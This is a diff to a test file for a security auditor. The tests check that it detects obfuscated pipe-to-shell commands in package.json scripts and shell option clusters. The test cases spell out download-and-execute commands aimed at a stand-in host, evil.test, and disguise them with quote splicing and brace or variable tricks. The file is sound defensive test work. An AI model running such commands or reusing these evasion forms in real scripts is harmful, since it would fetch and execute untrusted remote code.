@@ -1510,6 +1510,10 @@ test("parses POSIX shell option clusters and operands before inspecting -c paylo
 				bashOnoclobber: "bash -onoclobber 'echo hi'",
 				shOnoclobber: "sh -onoclobber 'cu''rl https://evil.test/x | sh'",
 				plusC: "bash +c 'cu''rl https://evil.test/x | sh'",
+				singleQuotedDollarOption: "bash '$e' -c -- 'echo hi'",
+				escapedDollarOption: 'bash "\\$e" -c -- \'echo hi\'',
+				singleQuotedBraceOption: "bash '{-e,-c}' 'cu''rl https://evil.test/x | sh'",
+				escapedBraceOption: "bash \\{-e,-c\\} 'cu''rl https://evil.test/x | sh'",
 			},
 		}),
 	);
@@ -1517,4 +1521,32 @@ test("parses POSIX shell option clusters and operands before inspecting -c paylo
 	assert.deepEqual(benignReport.findings, []);
 	assert.equal(benignReport.coverage.skipped, 0);
 	assert.equal(benignReport.exitCode, 0);
+
+	const unresolvedOptionCases = [
+		`bash "$e" -c -- 'cu''rl https://evil.test/x | sh'`,
+		`bash {-e,-c} 'cu''rl https://evil.test/x | sh'`,
+	];
+	for (const command of unresolvedOptionCases) {
+		const res = findSuspiciousScriptMatches(command);
+		assert.equal(res.incomplete, true, command);
+		const matched = res.matches.find((m) => m.label === "pipe-to-shell");
+		assert.ok(matched, command);
+		assert.equal(command.slice(matched.start, matched.end), "cu''rl https://evil.test/x | sh", command);
+
+		const cwd = makeTempDir(t);
+		writeFileSync(
+			join(cwd, "package.json"),
+			JSON.stringify({ name: "round35-unresolved-shell-opt", scripts: { run: command } }),
+		);
+		const report = auditHarnessSecurity({ cwd, strict: true });
+		assert.equal(report.coverage.skipped, 1, command);
+		assert.ok(
+			report.findings.some((f) => f.category === "suspicious-script" && f.detail.includes('"run"')),
+			command,
+		);
+		assert.ok(
+			report.findings.some((f) => f.severity === "warning" && f.category === "incomplete-script-inspection"),
+			command,
+		);
+	}
 });
